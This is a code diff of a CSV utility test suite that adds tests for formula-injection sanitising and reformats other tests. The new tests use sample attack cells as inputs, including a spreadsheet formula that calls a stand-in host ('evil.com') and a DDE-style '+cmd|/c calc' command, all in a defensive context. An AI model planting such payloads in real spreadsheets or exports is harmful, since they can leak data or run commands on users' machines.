@@ -14,6 +14,8 @@ import {
   readFileSample,
   detectDelimiterFromSample,
   sanitizeCSVValue,
+  sanitizeCsvInput,
+  sanitizeCsvRow,
   normalizeColumnName,
   estimateRowCount,
   validateCSVFile,
@@ -151,7 +153,8 @@ describe('csvUtils', () => {
 
   describe('detectDelimiterFromSample', () => {
     it('should detect comma delimiter', () => {
-      const sample = 'Name,Email,Phone\nJohn,john@example.com,1234567890\nJane,jane@example.com,0987654321';
+      const sample =
+        'Name,Email,Phone\nJohn,john@example.com,1234567890\nJane,jane@example.com,0987654321';
 
       const result = detectDelimiterFromSample(sample);
 
@@ -159,7 +162,8 @@ describe('csvUtils', () => {
     });
 
     it('should detect semicolon delimiter', () => {
-      const sample = 'Name;Email;Phone\nJohn;john@example.com;1234567890\nJane;jane@example.com;0987654321';
+      const sample =
+        'Name;Email;Phone\nJohn;john@example.com;1234567890\nJane;jane@example.com;0987654321';
 
       const result = detectDelimiterFromSample(sample);
 
@@ -167,7 +171,8 @@ describe('csvUtils', () => {
     });
 
     it('should detect tab delimiter', () => {
-      const sample = 'Name\tEmail\tPhone\nJohn\tjohn@example.com\t1234567890\nJane\tjane@example.com\t0987654321';
+      const sample =
+        'Name\tEmail\tPhone\nJohn\tjohn@example.com\t1234567890\nJane\tjane@example.com\t0987654321';
 
       const result = detectDelimiterFromSample(sample);
 
@@ -175,7 +180,8 @@ describe('csvUtils', () => {
     });
 
     it('should prefer delimiter with consistent count', () => {
-      const sample = 'Name,Email,Phone\nJohn,john@example.com,1234567890\nJane,jane@example.com,0987654321';
+      const sample =
+        'Name,Email,Phone\nJohn,john@example.com,1234567890\nJane,jane@example.com,0987654321';
 
       const result = detectDelimiterFromSample(sample);
 
@@ -207,7 +213,8 @@ describe('csvUtils', () => {
     });
 
     it('should handle mixed delimiters (choose most consistent)', () => {
-      const sample = 'Name,Email,Phone\nJohn,john@example.com;extra,1234567890\nJane,jane@example.com,0987654321';
+      const sample =
+        'Name,Email,Phone\nJohn,john@example.com;extra,1234567890\nJane,jane@example.com,0987654321';
 
       const result = detectDelimiterFromSample(sample);
 
@@ -251,7 +258,87 @@ describe('csvUtils', () => {
     });
 
     it('should handle values with quotes in middle', () => {
-      expect(sanitizeCSVValue('value "with" quotes')).toBe('value "with" quotes');
+      expect(sanitizeCSVValue('value "with" quotes')).toBe(
+        'value "with" quotes'
+      );
+    });
+  });
+
+  // Story 10.1 post-review W2: formula-injection protection on INPUT.
+  // This is distinct from sanitizeCSVValue (trim/unquote formatting) —
+  // sanitizeCsvInput specifically neutralizes OWASP CSV injection by
+  // prepending a single quote to cells starting with =, +, -, or @.
+  describe('sanitizeCsvInput', () => {
+    it('should prepend a single quote to cells starting with =', () => {
+      expect(sanitizeCsvInput('=IMPORTXML("evil.com")')).toBe(
+        '\'=IMPORTXML("evil.com")'
+      );
+      expect(sanitizeCsvInput('=SUM(A1:A10)')).toBe("'=SUM(A1:A10)");
+    });
+
+    it('should prepend a single quote to cells starting with +', () => {
+      expect(sanitizeCsvInput('+cmd|/c calc')).toBe("'+cmd|/c calc");
+    });
+
+    it('should prepend a single quote to cells starting with -', () => {
+      expect(sanitizeCsvInput('-2+3')).toBe("'-2+3");
+    });
+
+    it('should prepend a single quote to cells starting with @', () => {
+      expect(sanitizeCsvInput('@SUM(A1)')).toBe("'@SUM(A1)");
+    });
+
+    it('should leave benign cells unchanged', () => {
+      expect(sanitizeCsvInput('Alice Johnson')).toBe('Alice Johnson');
+      expect(sanitizeCsvInput('alice@example.com')).toBe('alice@example.com');
+      expect(sanitizeCsvInput('123 Main St')).toBe('123 Main St');
+      expect(sanitizeCsvInput('Senior Engineer')).toBe('Senior Engineer');
+    });
+
+    it('should leave cells with = in the middle unchanged', () => {
+      expect(sanitizeCsvInput('x = 5')).toBe('x = 5');
+      expect(sanitizeCsvInput('key=value')).toBe('key=value');
+    });
+
+    it('should leave empty strings unchanged', () => {
+      expect(sanitizeCsvInput('')).toBe('');
+    });
+
+    it('should handle non-string values safely', () => {
+      expect(sanitizeCsvInput(null as any)).toBe(null);
+      expect(sanitizeCsvInput(undefined as any)).toBe(undefined);
+      expect(sanitizeCsvInput(42 as any)).toBe(42);
+    });
+  });
+
+  describe('sanitizeCsvRow', () => {
+    it('should sanitize every cell value in a row', () => {
+      const row = {
+        firstName: 'Alice',
+        lastName: '=cmd',
+        email: 'alice@acme.com',
+        notes: '+malicious',
+        title: 'CEO',
+      };
+      expect(sanitizeCsvRow(row)).toEqual({
+        firstName: 'Alice',
+        lastName: "'=cmd",
+        email: 'alice@acme.com',
+        notes: "'+malicious",
+        title: 'CEO',
+      });
+    });
+
+    it('should return a new object without mutating the input', () => {
+      const row = { a: '=BAD' };
+      const sanitized = sanitizeCsvRow(row);
+      expect(row.a).toBe('=BAD'); // input unchanged
+      expect(sanitized.a).toBe("'=BAD");
+      expect(sanitized).not.toBe(row);
+    });
+
+    it('should handle empty rows', () => {
+      expect(sanitizeCsvRow({})).toEqual({});
     });
   });
 
@@ -297,7 +384,8 @@ describe('csvUtils', () => {
 
   describe('estimateRowCount', () => {
     it('should estimate row count based on sample', () => {
-      const sampleContent = 'Name,Email\nJohn,john@example.com\nJane,jane@example.com';
+      const sampleContent =
+        'Name,Email\nJohn,john@example.com\nJane,jane@example.com';
       const mockBuffer = Buffer.from(sampleContent);
 
       vi.mocked(fs.statSync).mockReturnValue({ size: 10000 } as any);
@@ -320,7 +408,7 @@ describe('csvUtils', () => {
       const mockBuffer = Buffer.from(sampleContent);
 
       vi.mocked(fs.existsSync).mockReturnValue(true);
-      vi.mocked(fs.statSync).mockImplementation(() => ({ size: 100 } as any));
+      vi.mocked(fs.statSync).mockImplementation(() => ({ size: 100 }) as any);
       vi.mocked(fs.openSync).mockReturnValue(3 as any);
       vi.mocked(fs.readSync).mockImplementation((fd, buffer: any) => {
         mockBuffer.copy(buffer);
@@ -361,7 +449,7 @@ describe('csvUtils', () => {
       const result = validateCSVFile('/path/to/file.txt');
 
       expect(result.valid).toBe(false);
-      expect(result.errors.some(e => e.includes('.csv'))).toBe(true);
+      expect(result.errors.some((e) => e.includes('.csv'))).toBe(true);
     });
 
     it('should reject empty file', () => {
@@ -383,7 +471,7 @@ describe('csvUtils', () => {
       const result = validateCSVFile('/path/to/large.csv');
 
       expect(result.valid).toBe(false);
-      expect(result.errors.some(e => e.includes('50MB'))).toBe(true);
+      expect(result.errors.some((e) => e.includes('50MB'))).toBe(true);
     });
 
     it('should accept file at 50MB limit', () => {
